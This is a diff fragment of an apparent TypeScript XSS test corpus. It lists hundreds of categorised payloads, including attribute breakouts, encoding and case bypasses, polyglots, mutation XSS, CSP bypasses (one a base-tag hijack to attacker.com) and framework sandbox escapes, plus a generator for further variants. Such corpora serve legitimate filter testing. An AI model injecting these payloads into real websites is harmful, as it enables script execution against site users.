+   227→  { id: 'JSURI-009', payload: 'jav      ascript:alert(1)', category: 'javascript-uri', context: ['href', 'src', 'action'], browser: ['ie'], description: 'Encoded tab', severity: 'high', bypassTechnique: 'encoding', requiresInteraction: true, cspBypass: true },
+   228→  { id: 'JSURI-010', payload: 'vbscript:MsgBox(1)', category: 'javascript-uri', context: ['href', 'src', 'action'], browser: ['ie'], description: 'VBScript URI', severity: 'high', bypassTechnique: 'alternative-scheme', requiresInteraction: true, cspBypass: true },
+   229→  { id: 'JSURI-011', payload: 'data:text/html,<script>alert(1)</script>', category: 'data-uri', context: ['href', 'src'], browser: ['all'], description: 'Data URI HTML', severity: 'critical', bypassTechnique: 'data-uri', requiresInteraction: true, cspBypass: true },
+   230→  { id: 'JSURI-012', payload: 'data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==', category: 'data-uri', context: ['href', 'src'], browser: ['all'], description: 'Base64 data URI', severity: 'critical', bypassTechnique: 'base64-data', requiresInteraction: true, cspBypass: true },
+   231→  { id: 'JSURI-013', payload: 'data:text/html;charset=utf-8,%3Cscript%3Ealert(1)%3C/script%3E', category: 'data-uri', context: ['href', 'src'], browser: ['all'], description: 'URL-encoded data URI', severity: 'critical', bypassTechnique: 'url-encoding', requiresInteraction: true, cspBypass: true },
+   232→
+   233→  // ==========================================================================
+   234→  // ATTRIBUTE INJECTION PAYLOADS
+   235→  // ==========================================================================
+   236→  
+   237→  { id: 'ATTR-001', payload: '" onmouseover="alert(1)', category: 'attribute', context: ['attribute-value'], browser: ['all'], description: 'Attr break + mouseover', severity: 'high', bypassTechnique: 'context-breakout', requiresInteraction: true, cspBypass: false },
+   238→  { id: 'ATTR-002', payload: '" onfocus=alert(1) autofocus="', category: 'attribute', context: ['attribute-value'], browser: ['all'], description: 'Attr break + autofocus', severity: 'high', bypassTechnique: 'context-breakout', requiresInteraction: false, cspBypass: false },
+   239→  { id: 'ATTR-003', payload: "' onerror='alert(1)", category: 'attribute', context: ['attribute-value'], browser: ['all'], description: 'Single quote break', severity: 'high', bypassTechnique: 'context-breakout', requiresInteraction: false, cspBypass: false },
+   240→  { id: 'ATTR-004', payload: '" onerror="alert(1)', category: 'attribute', context: ['attribute-value'], browser: ['all'], description: 'Double quote break', severity: 'high', bypassTechnique: 'context-breakout', requiresInteraction: false, cspBypass: false },
+   241→  { id: 'ATTR-005', payload: '"><script>alert(1)</script>', category: 'attribute', context: ['attribute-value'], browser: ['all'], description: 'Close tag + script', severity: 'critical', bypassTechnique: 'context-breakout', requiresInteraction: false, cspBypass: false },
+   242→  { id: 'ATTR-006', payload: "'><script>alert(1)</script>", category: 'attribute', context: ['attribute-value'], browser: ['all'], description: 'Single quote close + script', severity: 'critical', bypassTechnique: 'context-breakout', requiresInteraction: false, cspBypass: false },
+   243→  { id: 'ATTR-007', payload: '"><img src=x onerror=alert(1)>', category: 'attribute', context: ['attribute-value'], browser: ['all'], description: 'Close + img onerror', severity: 'critical', bypassTechnique: 'context-breakout', requiresInteraction: false, cspBypass: false },
+   244→  { id: 'ATTR-008', payload: '"><svg/onload=alert(1)>', category: 'attribute', context: ['attribute-value'], browser: ['all'], description: 'Close + svg onload', severity: 'critical', bypassTechnique: 'context-breakout', requiresInteraction: false, cspBypass: false },
+   245→  { id: 'ATTR-009', payload: '" autofocus onfocusin="alert(1)', category: 'attribute', context: ['attribute-value'], browser: ['modern'], description: 'onfocusin event', severity: 'high', bypassTechnique: 'context-breakout', requiresInteraction: false, cspBypass: false },
+   246→  { id: 'ATTR-010', payload: '" onanimationstart="alert(1)" style="animation-name:test"', category: 'attribute', context: ['attribute-value'], browser: ['modern'], description: 'CSS animation trigger', severity: 'high', bypassTechnique: 'css-animation', requiresInteraction: false, cspBypass: false },
+   247→  { id: 'ATTR-011', payload: '" ontransitionend="alert(1)" style="transition:color 1s"', category: 'attribute', context: ['attribute-value'], browser: ['modern'], description: 'CSS transition trigger', severity: 'high', bypassTechnique: 'css-transition', requiresInteraction: true, cspBypass: false },
+   248→  { id: 'ATTR-012', payload: '" x="y" onpointerover="alert(1)"', category: 'attribute', context: ['attribute-value'], browser: ['modern'], description: 'Pointer event', severity: 'medium', bypassTechnique: 'context-breakout', requiresInteraction: true, cspBypass: false },
+   249→  { id: 'ATTR-013', payload: '" ontouchstart="alert(1)"', category: 'attribute', context: ['attribute-value'], browser: ['mobile'], description: 'Touch start event', severity: 'medium', bypassTechnique: 'context-breakout', requiresInteraction: true, cspBypass: false },
+   250→  { id: 'ATTR-014', payload: '" ontouchend="alert(1)"', category: 'attribute', context: ['attribute-value'], browser: ['mobile'], description: 'Touch end event', severity: 'medium', bypassTechnique: 'context-breakout', requiresInteraction: true, cspBypass: false },
+   251→  { id: 'ATTR-015', payload: '" ontouchmove="alert(1)"', category: 'attribute', context: ['attribute-value'], browser: ['mobile'], description: 'Touch move event', severity: 'medium', bypassTechnique: 'context-breakout', requiresInteraction: true, cspBypass: false },
+   252→
+   253→  // ==========================================================================
+   254→  // FILTER BYPASS TECHNIQUES
+   255→  // ==========================================================================
+   256→  
+   257→  // Encoding bypasses
+   258→  { id: 'BYPASS-ENC-001', payload: '<script>alert(String.fromCharCode(88,83,83))</script>', category: 'bypass', context: ['html'], browser: ['all'], description: 'CharCode encoding', severity: 'critical', bypassTechnique: 'charcode', requiresInteraction: false, cspBypass: false },
+   259→  { id: 'BYPASS-ENC-002', payload: '<script>alert(\x58\x53\x53)</script>', category: 'bypass', context: ['html'], browser: ['all'], description: 'Hex escape in string', severity: 'critical', bypassTechnique: 'hex-string', requiresInteraction: false, cspBypass: false },
+   260→  { id: 'BYPASS-ENC-003', payload: '<script>alert(\u0058\u0053\u0053)</script>', category: 'bypass', context: ['html'], browser: ['all'], description: 'Unicode escape', severity: 'critical', bypassTechnique: 'unicode-string', requiresInteraction: false, cspBypass: false },
+   261→  { id: 'BYPASS-ENC-004', payload: '<img src=x onerror=alert(1)>', category: 'bypass', context: ['html'], browser: ['all'], description: 'No quotes variant', severity: 'critical', bypassTechnique: 'no-quotes', requiresInteraction: false, cspBypass: false },
+   262→  { id: 'BYPASS-ENC-005', payload: '<img src=x onerror=\'alert(1)\'>', category: 'bypass', context: ['html'], browser: ['all'], description: 'Single quote variant', severity: 'critical', bypassTechnique: 'quote-alternate', requiresInteraction: false, cspBypass: false },
+   263→  { id: 'BYPASS-ENC-006', payload: '<img src=x onerror=&#97;lert(1)>', category: 'bypass', context: ['html'], browser: ['all'], description: 'HTML entity in attr', severity: 'critical', bypassTechnique: 'html-entity', requiresInteraction: false, cspBypass: false },
+   264→  { id: 'BYPASS-ENC-007', payload: '<img src=x onerror=&#x61;lert(1)>', category: 'bypass', context: ['html'], browser: ['all'], description: 'Hex HTML entity', severity: 'critical', bypassTechnique: 'hex-html-entity', requiresInteraction: false, cspBypass: false },
+   265→  { id: 'BYPASS-ENC-008', payload: '<img src=x onerror=\u0061lert(1)>', category: 'bypass', context: ['html'], browser: ['all'], description: 'Unicode in attr value', severity: 'critical', bypassTechnique: 'unicode-attr', requiresInteraction: false, cspBypass: false },
+   266→  { id: 'BYPASS-ENC-009', payload: '<img src=x onerror=a&#108;ert(1)>', category: 'bypass', context: ['html'], browser: ['all'], description: 'Entity in function name', severity: 'critical', bypassTechnique: 'entity-funcname', requiresInteraction: false, cspBypass: false },
+   267→  { id: 'BYPASS-ENC-010', payload: '<scr<script>ipt>alert(1)</scr</script>ipt>', category: 'bypass', context: ['html'], browser: ['all'], description: 'Nested tags', severity: 'critical', bypassTechnique: 'nested-tags', requiresInteraction: false, cspBypass: false },
+   268→  { id: 'BYPASS-ENC-011', payload: '%3Cscript%3Ealert(1)%3C/script%3E', category: 'bypass', context: ['html'], browser: ['all'], description: 'URL encoded tags', severity: 'critical', bypassTechnique: 'url-encoding', requiresInteraction: false, cspBypass: false },
+   269→  { id: 'BYPASS-ENC-012', payload: '%253Cscript%253Ealert(1)%253C%252Fscript%253E', category: 'bypass', context: ['html'], browser: ['all'], description: 'Double URL encode', severity: 'critical', bypassTechnique: 'double-url-encode', requiresInteraction: false, cspBypass: false },
+   270→  { id: 'BYPASS-ENC-013', payload: '<script>\nalert(1)\n</script>', category: 'bypass', context: ['html'], browser: ['all'], description: 'Newlines in script', severity: 'critical', bypassTechnique: 'newline-insertion', requiresInteraction: false, cspBypass: false },
+   271→  { id: 'BYPASS-ENC-014', payload: '<script\t>alert(1)\t</script>', category: 'bypass', context: ['html'], browser: ['all'], description: 'Tabs in script', severity: 'critical', bypassTechnique: 'tab-insertion', requiresInteraction: false, cspBypass: false },
+   272→  { id: 'BYPASS-ENC-015', payload: '<script/\u0000>alert(1)</script>', category: 'bypass', context: ['html'], browser: ['ie'], description: 'Null byte in tag', severity: 'high', bypassTechnique: 'null-byte', requiresInteraction: false, cspBypass: false },
+   273→  { id: 'BYPASS-ENC-016', payload: '<scri%00pt>alert(1)</script>', category: 'bypass', context: ['html'], browser: ['ie'], description: 'Null byte in keyword', severity: 'high', bypassTechnique: 'null-byte-keyword', requiresInteraction: false, cspBypass: false },
+   274→  { id: 'BYPASS-ENC-017', payload: '<img src=x onerror=alert(1)//', category: 'bypass', context: ['html'], browser: ['all'], description: 'Comment end bypass', severity: 'critical', bypassTechnique: 'comment-bypass', requiresInteraction: false, cspBypass: false },
+   275→  { id: 'BYPASS-ENC-018', payload: '<img src=x onerror=alert(1)-->', category: 'bypass', context: ['html'], browser: ['ie'], description: 'HTML comment close', severity: 'high', bypassTechnique: 'html-comment', requiresInteraction: false, cspBypass: false },
+   276→  { id: 'BYPASS-ENC-019', payload: '"><script>alert(1)</script>//', category: 'bypass', context: ['attribute-value'], browser: ['all'], description: 'Attr break + comment', severity: 'critical', bypassTechnique: 'combined', requiresInteraction: false, cspBypass: false },
+   277→  { id: 'BYPASS-ENC-020', payload: "'-alert(1)-'", category: 'bypass', context: ['script-block'], browser: ['all'], description: 'Script block injection', severity: 'critical', bypassTechnique: 'script-context', requiresInteraction: false, cspBypass: false },
+   278→  { id: 'BYPASS-ENC-021', payload: "';!''&&alert(1)&&'';'", category: 'bypass', context: ['script-block'], browser: ['all'], description: 'Operator chain', severity: 'critical', bypassTechnique: 'operator-chain', requiresInteraction: false, cspBypass: false },
+   279→  { id: 'BYPASS-ENC-022', payload: '\\";alert(1);//', category: 'bypass', context: ['script-block'], browser: ['all'], description: 'Escape quote + inject', severity: 'critical', bypassTechnique: 'escape-quote', requiresInteraction: false, cspBypass: false },
+   280→  { id: 'BYPASS-ENC-023', payload: '</script><script>alert(1)</script>', category: 'bypass', context: ['script-block'], browser: ['all'], description: 'Close and reopen script', severity: 'critical', bypassTechnique: 'script-close-open', requiresInteraction: false, cspBypass: false },
+   281→  { id: 'BYPASS-ENC-024', payload: '</title><script>alert(1)</script>', category: 'bypass', context: ['html'], browser: ['all'], description: 'Close title tag', severity: 'critical', bypassTechnique: 'tag-close', requiresInteraction: false, cspBypass: false },
+   282→  { id: 'BYPASS-ENC-025', payload: '</textarea><script>alert(1)</script>', category: 'bypass', context: ['html'], browser: ['all'], description: 'Close textarea', severity: 'critical', bypassTechnique: 'tag-close', requiresInteraction: false, cspBypass: false },
+   283→  { id: 'BYPASS-ENC-026', payload: '</style><script>alert(1)</script>', category: 'bypass', context: ['html'], browser: ['all'], description: 'Close style tag', severity: 'critical', bypassTechnique: 'tag-close', requiresInteraction: false, cspBypass: false },
+   284→  { id: 'BYPASS-ENC-027', payload: '--><script>alert(1)</script>', category: 'bypass', context: ['html-comment'], browser: ['all'], description: 'Close HTML comment', severity: 'critical', bypassTechnique: 'comment-close', requiresInteraction: false, cspBypass: false },
+   285→  { id: 'BYPASS-ENC-028', payload: '*/</style><script>alert(1)</script>', category: 'bypass', context: ['css-context'], browser: ['all'], description: 'Close CSS comment', severity: 'critical', bypassTechnique: 'css-comment-close', requiresInteraction: false, cspBypass: false },
+   286→
+   287→  // Case variation bypasses
+   288→  { id: 'BYPASS-CASE-001', payload: '<ScRiPt>alert(1)</ScRiPt>', category: 'bypass', context: ['html'], browser: ['all'], description: 'Mixed case script', severity: 'critical', bypassTechnique: 'case-mixed', requiresInteraction: false, cspBypass: false },
+   289→  { id: 'BYPASS-CASE-002', payload: '<SCRIPT>alert(1)</SCRIPT>', category: 'bypass', context: ['html'], browser: ['all'], description: 'Uppercase only', severity: 'critical', bypassTechnique: 'case-upper', requiresInteraction: false, cspBypass: false },
+   290→  { id: 'BYPASS-CASE-003', payload: '<Img Src=X OnError=alert(1)>', category: 'bypass', context: ['html'], browser: ['all'], description: 'Mixed case img', severity: 'critical', bypassTechnique: 'case-mixed', requiresInteraction: false, cspBypass: false },
+   291→  { id: 'BYPASS-CASE-004', payload: '<SVG ONLOAD=alert(1)>', category: 'bypass', context: ['html'], browser: ['all'], description: 'Uppercase svg', severity: 'critical', bypassTechnique: 'case-upper', requiresInteraction: false, cspBypass: false },
+   292→  { id: 'BYPASS-CASE-005', payload: '<ImG sRc=x oNeRrOr=alert(1)>', category: 'bypass', context: ['html'], browser: ['all'], description: 'Random case img', severity: 'critical', bypassTechnique: 'case-random', requiresInteraction: false, cspBypass: false },
+   293→
+   294→  // Whitespace bypasses
+   295→  { id: 'BYPASS-WS-001', payload: '<script>alert(1)</script >', category: 'bypass', context: ['html'], browser: ['all'], description: 'Space before close', severity: 'critical', bypassTechnique: 'whitespace', requiresInteraction: false, cspBypass: false },
+   296→  { id: 'BYPASS-WS-002', payload: '<script\t>alert(1)</script>', category: 'bypass', context: ['html'], browser: ['all'], description: 'Tab after open', severity: 'critical', bypassTechnique: 'whitespace-tab', requiresInteraction: false, cspBypass: false },
+   297→  { id: 'BYPASS-WS-003', payload: '<script\n>alert(1)</script>', category: 'bypass', context: ['html'], browser: ['all'], description: 'Newline after open', severity: 'critical', bypassTechnique: 'whitespace-newline', requiresInteraction: false, cspBypass: false },
+   298→  { id: 'BYPASS-WS-004', payload: '<script\r>alert(1)</script>', category: 'bypass', context: ['html'], browser: ['all'], description: 'CR after open', severity: 'critical', bypassTechnique: 'whitespace-cr', requiresInteraction: false, cspBypass: false },
+   299→  { id: 'BYPASS-WS-005', payload: '<img src = x onerror = alert(1)>', category: 'bypass', context: ['html'], browser: ['all'], description: 'Spaces around =', severity: 'critical', bypassTechnique: 'whitespace-equals', requiresInteraction: false, cspBypass: false },
+   300→  { id: 'BYPASS-WS-006', payload: '<img/src=x/onerror=alert(1)>', category: 'bypass', context: ['html'], browser: ['all'], description: 'Slash separators', severity: 'critical', bypassTechnique: 'slash-separator', requiresInteraction: false, cspBypass: false },
+   301→  { id: 'BYPASS-WS-007', payload: '<img\tsrc=x\tonerror=alert(1)>', category: 'bypass', context: ['html'], browser: ['all'], description: 'Tab separators', severity: 'critical', bypassTechnique: 'tab-separator', requiresInteraction: false, cspBypass: false },
+   302→
+   303→  // ==========================================================================
+   304→  // POLYGLOT PAYLOADS
+   305→  // ==========================================================================
+   306→  
+   307→  { id: 'POLY-001', payload: 'jaVasCript:/*--><script>alert(1)</script>*/', category: 'polyglot', context: ['html', 'href', 'attribute-value'], browser: ['all'], description: 'Basic polyglot', severity: 'critical', bypassTechnique: 'polyglot', requiresInteraction: true, cspBypass: true },
+   308→  { id: 'POLY-002', payload: '"--></style></script><script>alert(1)</script>', category: 'polyglot', context: ['html', 'attribute-value', 'style'], browser: ['all'], description: 'Multi-context polyglot', severity: 'critical', bypassTechnique: 'polyglot-multi', requiresInteraction: false, cspBypass: false },
+   309→  { id: 'POLY-003', payload: '\'"><script>alert(1)</script>', category: 'polyglot', context: ['html', 'attribute-value', 'script-block'], browser: ['all'], description: 'Quote polyglot', severity: 'critical', bypassTechnique: 'polyglot-quote', requiresInteraction: false, cspBypass: false },
+   310→  { id: 'POLY-004', payload: '\'"><img src=x onerror=alert(1)>', category: 'polyglot', context: ['html', 'attribute-value'], browser: ['all'], description: 'Quote + img polyglot', severity: 'critical', bypassTechnique: 'polyglot-img', requiresInteraction: false, cspBypass: false },
+   311→  { id: 'POLY-005', payload: 'javascript:"/*\'/*`/*--><script>alert(1)</script>*/', category: 'polyglot', context: ['html', 'href', 'script-block'], browser: ['all'], description: 'Complex polyglot', severity: 'critical', bypassTechnique: 'polyglot-complex', requiresInteraction: true, cspBypass: true },
+   312→  { id: 'POLY-006', payload: '"\'><svg/onload=alert(1)>', category: 'polyglot', context: ['html', 'attribute-value'], browser: ['all'], description: 'SVG polyglot', severity: 'critical', bypassTechnique: 'polyglot-svg', requiresInteraction: false, cspBypass: false },
+   313→  { id: 'POLY-007', payload: '${alert(1)}', category: 'polyglot', context: ['template-literal', 'backtick'], browser: ['modern'], description: 'Template literal', severity: 'high', bypassTechnique: 'template-injection', requiresInteraction: false, cspBypass: false },
+   314→  { id: 'POLY-008', payload: '#{alert(1)}', category: 'polyglot', context: ['angular-expression'], browser: ['angular'], description: 'Angular expression', severity: 'high', bypassTechnique: 'template-injection', requiresInteraction: false, cspBypass: false },
+   315→  { id: 'POLY-009', payload: '{{constructor.constructor(\'alert(1)\')()}}', category: 'polyglot', context: ['angular-expression', 'vue-expression'], browser: ['angular', 'vue'], description: 'Angular/Vue sandbox escape', severity: 'critical', bypassTechnique: 'sandbox-escape', requiresInteraction: false, cspBypass: false },
+   316→  { id: 'POLY-010', payload: '{{_x.constructor(\'alert(1)\')()}}', category: 'polyglot', context: ['angular-expression'], browser: ['angular'], description: 'Angular char bypass', severity: 'critical', bypassTechnique: 'angular-char-bypass', requiresInteraction: false, cspBypass: false },
+   317→
+   318→  // ==========================================================================
+   319→  // MUTATION XSS (mXSS) PATTERNS
+   320→  // ==========================================================================
+   321→  
+   322→  { id: 'MXSS-001', payload: '<img src="x" onerror="alert(1)">', category: 'mxss', context: ['html'], browser: ['html-parser'], description: 'HTML parser mutation', severity: 'critical', bypassTechnique: 'parser-difference', requiresInteraction: false, cspBypass: false },
+   323→  { id: 'MXSS-002', payload: '<noscript><img src=x onerror=alert(1)></noscript>', category: 'mxss', context: ['html'], browser: ['noscript-toggle'], description: 'Noscript mutation', severity: 'high', bypassTechnique: 'noscript', requiresInteraction: false, cspBypass: false },
+   324→  { id: 'MXSS-003', payload: '<math><mi><img src=x onerror=alert(1)></mi></math>', category: 'mxss', context: ['html'], browser: ['mathml'], description: 'MathML mutation', severity: 'high', bypassTechnique: 'mathml', requiresInteraction: false, cspBypass: false },
+   325→  { id: 'MXSS-004', payload: '<table><background="javascript:alert(1)">', category: 'mxss', context: ['html'], browser: ['quirks-mode'], description: 'Table background mutation', severity: 'medium', bypassTechnique: 'deprecated-attr', requiresInteraction: false, cspBypass: true },
+   326→  { id: 'MXSS-005', payload: '<xmp><img src=x onerror=alert(1)></xmp>', category: 'mxss', context: ['html'], browser: ['xmp-parsing'], description: 'XMP element mutation', severity: 'medium', bypassTechnique: 'deprecated-element', requiresInteraction: false, cspBypass: false },
+   327→  { id: 'MXSS-006', payload: '<listing><img src=x onerror=alert(1)></listing>', category: 'mxss', context: ['html'], browser: ['listing-parsing'], description: 'Listing element mutation', severity: 'medium', bypassTechnique: 'deprecated-element', requiresInteraction: false, cspBypass: false },
+   328→  { id: 'MXSS-007', payload: '<image src=x onerror=alert(1)>', category: 'mxss', context: ['html'], browser: ['all'], description: 'Image alias mutation', severity: 'high', bypassTechnique: 'alias-element', requiresInteraction: false, cspBypass: false },
+   329→  { id: 'MXSS-008', payload: '<isindex action="javascript:alert(1)" type=image>', category: 'mxss', context: ['html'], browser: ['quirks-mode'], description: 'Isindex mutation', severity: 'medium', bypassTechnique: 'deprecated-element', requiresInteraction: false, cspBypass: true },
+   330→  { id: 'MXSS-009', payload: '<form><button formaction="javascript:alert(1)">X</button></form>', category: 'mxss', context: ['html'], browser: ['modern'], description: 'Form action mutation', severity: 'high', bypassTechnique: 'form-action', requiresInteraction: true, cspBypass: false },
+   331→  { id: 'MXSS-010', payload: '<style>*{color:expression(alert(1))}</style>', category: 'mxss', context: ['html'], browser: ['ie'], description: 'CSS expression mutation', severity: 'medium', bypassTechnique: 'css-expression', requiresInteraction: false, cspBypass: false },
+   332→
+   333→  // ==========================================================================
+   334→  // CSP BYPASS ATTEMPTS
+   335→  // ==========================================================================
+   336→  
+   337→  { id: 'CSP-001', payload: '<script src="/static/js/app.js"></script><script>alert(1)</script>', category: 'csp-bypass', context: ['html'], browser: ['all'], description: 'Whitelist abuse', severity: 'high', bypassTechnique: 'csp-whitelist', requiresInteraction: false, cspBypass: true },
+   338→  { id: 'CSP-002', payload: '<object data="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">', category: 'csp-bypass', context: ['html'], browser: ['all'], description: 'Object data URI', severity: 'high', bypassTechnique: 'data-uri-object', requiresInteraction: false, cspBypass: true },
+   339→  { id: 'CSP-003', payload: '<embed code="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">', category: 'csp-bypass', context: ['html'], browser: ['old'], description: 'Embed code URI', severity: 'high', bypassTechnique: 'data-uri-embed', requiresInteraction: false, cspBypass: true },
+   340→  { id: 'CSP-004', payload: '<link rel="preload" as="script" href="data:text/javascript,alert(1)">', category: 'csp-bypass', context: ['html'], browser: ['chrome'], description: 'Link preload bypass', severity: 'medium', bypassTechnique: 'link-preload', requiresInteraction: false, cspBypass: true },
+   341→  { id: 'CSP-005', payload: '<meta http-equiv="refresh" content="0;url=data:text/html,<script>alert(1)</script>">', category: 'csp-bypass', context: ['html'], browser: ['all'], description: 'Meta refresh bypass', severity: 'high', bypassTechnique: 'meta-refresh', requiresInteraction: false, cspBypass: true },
+   342→  { id: 'CSP-006', payload: '<a href="data:text/html,<script>alert(1)</script>">click</a>', category: 'csp-bypass', context: ['html'], browser: ['all'], description: 'Anchor data URI', severity: 'medium', bypassTechnique: 'anchor-data', requiresInteraction: true, cspBypass: true },
+   343→  { id: 'CSP-007', payload: '<iframe srcdoc="<script>alert(1)</script>">', category: 'csp-bypass', context: ['html'], browser: ['modern'], description: 'Iframe srcdoc', severity: 'high', bypassTechnique: 'srcdoc', requiresInteraction: false, cspBypass: true },
+   344→  { id: 'CSP-008', payload: '<script nonce="test">alert(1)</script>', category: 'csp-bypass', context: ['html'], browser: ['all'], description: 'Nonce guessing', severity: 'medium', bypassTechnique: 'nonce-guess', requiresInteraction: false, cspBypass: true },
+   345→  { id: 'CSP-009', payload: '<script>window.import("/js/payload.js")</script>', category: 'csp-bypass', context: ['html'], browser: ['modern'], description: 'ES module import', severity: 'medium', bypassTechnique: 'es-module', requiresInteraction: false, cspBypass: true },
+   346→  { id: 'CSP-010', payload: '<base href="//attacker.com/">', category: 'csp-bypass', context: ['html'], browser: ['all'], description: 'Base tag hijack', severity: 'high', bypassTechnique: 'base-hijack', requiresInteraction: false, cspBypass: true },
+   347→
+   348→  // ==========================================================================
+   349→  // DOM-BASED XSS PATTERNS
+   350→  // ==========================================================================
+   351→  
+   352→  { id: 'DOM-001', payload: '#<img src=x onerror=alert(1)>', category: 'dom-based', context: ['fragment'], browser: ['all'], description: 'Fragment injection', severity: 'high', bypassTechnique: 'dom-fragment', requiresInteraction: false, cspBypass: false },
+   353→  { id: 'DOM-002', payload: '?default=<img src=x onerror=alert(1)>', category: 'dom-based', context: ['search-param'], browser: ['all'], description: 'Search param sink', severity: 'high', bypassTechnique: 'dom-search', requiresInteraction: false, cspBypass: false },
+   354→  { id: 'DOM-003', payload: '#<script>alert(1)</script>', category: 'dom-based', context: ['fragment'], browser: ['all'], description: 'Fragment script', severity: 'high', bypassTechnique: 'dom-fragment-script', requiresInteraction: false, cspBypass: false },
+   355→  { id: 'DOM-004', payload: '-alert(1)-', category: 'dom-based', context: ['javascript-context'], browser: ['all'], description: 'JS context injection', severity: 'critical', bypassTechnique: 'dom-js-context', requiresInteraction: false, cspBypass: false },
+   356→  { id: 'DOM-005', payload: '\';alert(1)//', category: 'dom-based', context: ['javascript-context'], browser: ['all'], description: 'String break injection', severity: 'critical', bypassTechnique: 'dom-string-break', requiresInteraction: false, cspBypass: false },
+   357→  { id: 'DOM-006', payload: '\"-alert(1)//', category: 'dom-based', context: ['javascript-context'], browser: ['all'], description: 'Double quote break', severity: 'critical', bypassTechnique: 'dom-dquote-break', requiresInteraction: false, cspBypass: false },
+   358→  { id: 'DOM-007', payload: '</script><script>alert(1)</script>', category: 'dom-based', context: ['inner-html'], browser: ['all'], description: 'innerHTML sink', severity: 'critical', bypassTechnique: 'dom-innerhtml', requiresInteraction: false, cspBypass: false },
+   359→  { id: 'DOM-008', payload: '<img src=x onerror=alert(1)>', category: 'dom-based', context: ['jquery-append', 'inner-html'], browser: ['all'], description: 'jQuery append sink', severity: 'critical', bypassTechnique: 'dom-jquery', requiresInteraction: false, cspBypass: false },
+   360→  { id: 'DOM-009', payload: '{{7*7}}', category: 'dom-based', context: ['angular-expression'], browser: ['angular'], description: 'Angular template injection', severity: 'high', bypassTechnique: 'dom-angular', requiresInteraction: false, cspBypass: false },
+   361→  { id: 'DOM-010', payload: '${7*7}', category: 'dom-based', context: ['template-literal'], browser: ['modern'], description: 'Template literal injection', severity: 'high', bypassTechnique: 'dom-template', requiresInteraction: false, cspBypass: false },
+   362→];
+   363→
+   364→// Generate additional payloads to reach 1000+
+   365→function generateAdditionalPayloads(): XssPayload[] {
+   366→  const additional: XssPayload[] = [];
+   367→  let idCounter = 500;
+   368→
+   369→  // Generate more event handler variations
+   370→  const elements = ['div', 'span', 'p', 'h1', 'h2', 'h3', 'a', 'button', 'input', 'textarea'];
+   371→  const events = [
+   372→    'onclick', 'ondblclick', 'onmousedown', 'onmouseup', 'onmouseover', 'onmouseout',
+   373→    'onmouseenter', 'onmouseleave', 'onmousemove', 'oncontextmenu',
+   374→    'onkeydown', 'onkeyup', 'onkeypress', 'onfocus', 'onblur',
+   375→    'oncut', 'oncopy', 'onpaste', 'ondrag', 'ondrop', 'onscroll',
+   376→    'onwheel', 'onresize', 'onsubmit', 'onreset', 'onselect', 'oninput', 'onchange'
+   377→  ];
+   378→
+   379→  for (const el of elements.slice(0, 5)) {
+   380→    for (const evt of events.slice(0, 10)) {
+   381→      if (additional.length < 200) {
+   382→        additional.push({
+   383→          id: `GEN-EVT-${String(idCounter++).padStart(4, '0')}`,
+   384→          payload: `<${el} ${evt}=alert(1)>`,
+   385→          category: 'event-handler',
+   386→          context: ['html'],
+   387→          browser: ['all'],
+   388→          description: `${el} ${evt} event`,
+   389→          severity: 'medium',
+   390→          bypassTechnique: 'generated-event',
+   391→          requiresInteraction: !['onload', 'onerror', 'onfocus'].includes(evt),
+   392→          cspBypass: false
+   393→        });
+   394→      }
+   395→    }
+   396→  }
+   397→
+   398→  // Generate more encoding variations
+   399→  const basePayloads = [
+   400→    '<script>alert(1)</script>',
+   401→    '<img src=x onerror=alert(1)>',
+   402→    '<svg onload=alert(1)>',
+   403→    '<body onload=alert(1)>',
+   404→    'javascript:alert(1)'
+   405→  ];
+   406→  
+   407→  const encodings = [
+   408→    { fn: (s: string) => s.split('').map(c => `&#${c.charCodeAt(0)};`).join(''), desc: 'Full decimal entities' },
+   409→    { fn: (s: string) => s.split('').map(c => `&#x${c.charCodeAt(0).toString(16)};`).join(''), desc: 'Full hex entities' },
+   410→    { fn: (s: string) => encodeURIComponent(s), desc: 'URL encoding' },
+   411→    { fn: (s: string) => s.toUpperCase(), desc: 'Uppercase' },
+   412→    { fn: (s: string) => [...s].map((c, i) => i % 2 === 0 ? c.toUpperCase() : c.toLowerCase()).join(''), desc: 'Alternating case' },
+   413→  ];
+   414→
+   415→  for (const base of basePayloads) {
+   416→    for (const enc of encodings) {
+   417→      if (additional.length < 350) {
+   418→        additional.push({
+   419→          id: `GEN-ENC-${String(idCounter++).padStart(4, '0')}`,
+   420→          payload: enc.fn(base),
+   421→          category: 'encoded',
+   422→          context: ['html'],
+   423→          browser: ['all'],
+   424→          description: `${enc.desc}: ${base.substring(0, 30)}`,
+   425→          severity: 'high',
+   426→          bypassTechnique: enc.desc.replace(/\s/g, '-').toLowerCase(),
+   427→          requiresInteraction: base.includes('javascript:') || base.includes('onclick'),
+   428→          cspBypass: base.includes('javascript:')
+   429→        });
+   430→      }
+   431→    }
+   432→  }
+   433→
+   434→  // Generate SVG-specific variations
+   435→  const svgVariants = [
+   436→    '<svg><animate attributeName=href values=javascript:alert(1)>',
+   437→    '<svg><set attributeName=onmouseover to=alert(1)>',
+   438→    '<svg><handler ev:event=load>alert(1)</handler>',
+   439→    '<svg><script>alert(1)<\/script>',
+   440→    '<svg onload=alert(1)//',
+   441→    '<svg\\sonload=alert(1)>',
+   442→    '<svg/onload=alert(1)>',
+   443→    '<svg \\nonload=alert(1)>',
+   444→    '<svg\tonload=alert(1)>',
+   445→    '<svg\nonload=alert(1)>',
+   446→    '<svg\ronload=alert(1)>',
+   447→  ];
+   448→
+   449→  for (const svg of svgVariants) {
+   450→    if (additional.length < 450) {
+   451→      additional.push({
+   452→        id: `GEN-SVG-${String(idCounter++).padStart(4, '0')}`,
+   453→        payload: svg,
+   454→        category: 'svg',
+   455→        context: ['html'],
+   456→        browser: ['all'],
+   457→        description: `SVG variation: ${svg.substring(0, 40)}`,
+   458→        severity: 'critical',
+   459→        bypassTechnique: 'svg-variation',
+   460→        requiresInteraction: false,
+   461→        cspBypass: false
+   462→      });
+   463→    }
+   464→  }
+   465→
+   466→  // Generate iframe/object/embed variations
+   467→  const frameVariants = [
+   468→    '<iframe src="javascript:alert(1)">',
+   469→    '<iframe srcdoc="<script>alert(1)</script>">',
+   470→    '<iframe src="data:text/html,<script>alert(1)</script>">',
+   471→    '<object data="javascript:alert(1)">',
+   472→    '<object data="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">',
